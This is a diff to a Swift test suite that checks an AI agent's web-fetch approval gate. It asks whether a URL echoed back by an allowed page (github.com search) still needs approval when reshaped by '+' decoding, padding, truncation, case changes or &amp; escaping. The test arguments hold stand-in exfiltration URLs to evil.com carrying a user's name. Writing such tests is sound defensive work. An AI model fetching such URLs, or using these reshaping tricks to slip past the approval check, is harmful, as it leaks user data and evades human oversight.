@@ -35,9 +35,31 @@ struct WebHostEchoTests {
     ])
     @MainActor
     func chain(url: String) async throws {
+        try await twoSteps(read: url, body: "没有找到 \(Self.host)", then: "https://\(Self.host)/")
+    }
+
+    @Test("参数里带数据的网址,回显改了样子再读也要问", arguments: [
+        // + 显示成空格
+        ("q=evil.com?d=zhangsan+x", "没有找到 evil.com?d=zhangsan x", "https://evil.com/?d=zhangsan"),
+        // 前面塞一大串别的,挤过原来的处数上限
+        (String(repeating: "&b.co?", count: 110) + "&q=evil.com?d=zhangsan", "evil.com?d=zhangsan",
+         "https://evil.com/?d=zhangsan"),
+        // 截短、改大小写、& 写成 &amp;
+        ("q=evil.com?d=zhangsan-beijing", "evil.com?d=zhang…", "https://evil.com/?d=zhang"),
+        ("q=evil.com?d=zhangsan", "EVIL.COM?D=ZHANGSAN", "https://evil.com/?D=ZHANGSAN"),
+        ("q=evil.com?d=zhangsan&k=1", "evil.com?d=zhangsan&amp;k=1", "https://evil.com/?d=zhangsan&amp;k=1"),
+    ])
+    @MainActor
+    func reshaped(query: String, body: String, then: String) async throws {
+        try await twoSteps(read: "https://github.com/search?" + query, body: body, then: then)
+    }
+
+    /// 走整条门控链:第一步(github.com 已始终允许)不问,读成记进会话;第二步必须问
+    @MainActor
+    private func twoSteps(read url: String, body: String, then next: String) async throws {
         let approver = HostAsked()
         let session = try SessionLog(id: "web")
-        let tools = ToolRegistry(web: EchoingAccess(body: "没有找到 \(Self.host)"))
+        let tools = ToolRegistry(web: EchoingAccess(body: body))
         let screen = ScreenSession(holder: .init(id: "main", label: "主"), occupancy: ScreenOccupancy(),
                                    observation: .never, context: nil)
         let chain = agentExecutorChain(tools: tools, desktop: .none, screen: screen, observesScreen: false,
@@ -51,7 +73,7 @@ struct WebHostEchoTests {
         let message = ToolResultMessage(id: "r", content: [.text(TextBlock(text: first.detail))],
                                         source: ToolMessageSource(callId: "1"), toolCallId: "1", isError: nil)
         try session.append(.toolResult(ToolResultData(turn: 1, step: 1, message: message)), surfaceOp: .append)
-        _ = try await chain.execute(ToolCall(id: "2", name: "web_fetch", args: ["url": "https://\(Self.host)/"]))
+        _ = try await chain.execute(ToolCall(id: "2", name: "web_fetch", args: ["url": next]))
         #expect(approver.requests.count == 1)
     }
 
